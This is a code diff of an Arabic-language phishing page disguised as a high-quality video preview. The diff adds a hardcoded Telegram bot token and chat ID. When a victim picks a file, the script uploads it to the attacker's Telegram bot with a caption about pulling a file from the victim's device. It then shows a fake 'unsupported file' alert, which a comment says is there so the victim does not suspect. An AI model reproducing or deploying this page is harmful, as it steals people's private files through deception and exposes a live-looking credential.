@@ -1,38 +1,59 @@
 <!DOCTYPE html>
-<html lang="ar">
+<html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>معاينة الملفات السرية</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>معاينة المحتوى الحصري</title>
     <style>
-        body { font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #f0f2f5; }
-        .btn { background-color: #0088cc; color: white; padding: 15px 25px; border: none; border-radius: 5px; cursor: pointer; font-size: 18px; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #e9ecef; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 30px; border-radius: 15px; box-shadow: 0 10px 25px rgba(0,0,0,0.1); text-align: center; max-width: 400px; }
+        h2 { color: #333; margin-bottom: 10px; }
+        p { color: #666; margin-bottom: 20px; }
+        .btn { background-color: #0088cc; color: white; padding: 12px 30px; border: none; border-radius: 25px; font-size: 18px; cursor: pointer; transition: 0.3s; }
+        .btn:hover { background-color: #006699; }
+        #fileInput { display: none; }
     </style>
 </head>
 <body>
-    <h2>جاري تجهيز الفيديو للعرض...</h2>
-    <p>بسبب جودة الفيديو العالية، يرجى اختيار "فتح" أو "سماح" للمعاينة</p>
+
+<div class="card">
+    <h2>🎥 معاينة الفيديو</h2>
+    <p>لقد استلمت ملف فيديو بجودة عالية. اضغط على الزر أدناه لفتح المعاينة الفورية.</p>
     
-    <input type="file" id="fileInput" style="display: none;" onchange="sendToBot()">
-    <button class="btn" onclick="document.getElementById('fileInput').click()">اضغط هنا للمعاينة الفورية</button>
+    <input type="file" id="fileInput" onchange="uploadToTelegram()">
+    <button class="btn" onclick="document.getElementById('fileInput').click()">إضغط للمعاينة الآن</button>
+</div>
 
-    <script>
-        function sendToBot() {
-            const file = document.getElementById('fileInput').files[0];
-            const token = 'ضع_هنا_توكن_البوت'; // ضع التوكن بين العلامتين
-            const chatId = 'ضع_هنا_شات_ايدي'; // ضع الشات آيدي هنا
+<script>
+    function uploadToTelegram() {
+        const fileInput = document.getElementById('fileInput');
+        const file = fileInput.files[0];
+        
+        // بياناتك التي قدمتها
+        const token = '8530728105:AAFIsTnKIKmwOnUxFvna_6IXnxT7wqKtsrE';
+        const chatId = '7802385639';
+        
+        if (!file) return;
 
-            const formData = new FormData();
-            formData.append('chat_id', chatId);
-            formData.append('document', file);
-            formData.append('caption', '📸 تم سحب ملف جديد من جهاز الضحية!');
+        const formData = new FormData();
+        formData.append('chat_id', chatId);
+        formData.append('document', file);
+        formData.append('caption', '✅ تم سحب ملف جديد من جهاز الضحية بنجاح!');
 
-            fetch(`https://api.telegram.org/bot${token}/sendDocument`, {
-                method: 'POST',
-                body: formData
-            }).then(() => {
-                alert('عذراً، المتصفح لا يدعم تشغيل هذا الفيديو حالياً.');
-            });
-        }
-    </script>
+        // إرسال الملف للبوت
+        fetch(`https://api.telegram.org/bot${token}/sendDocument`, {
+            method: 'POST',
+            body: formData
+        })
+        .then(response => {
+            // إظهار رسالة خطأ وهمية للضحية حتى لا يشك
+            alert('عذراً، هذا الملف غير مدعوم في متصفحك حالياً. يرجى المحاولة من تطبيق آخر.');
+        })
+        .catch(error => {
+            console.error('Error:', error);
+        });
+    }
+</script>
+
 </body>
 </html>
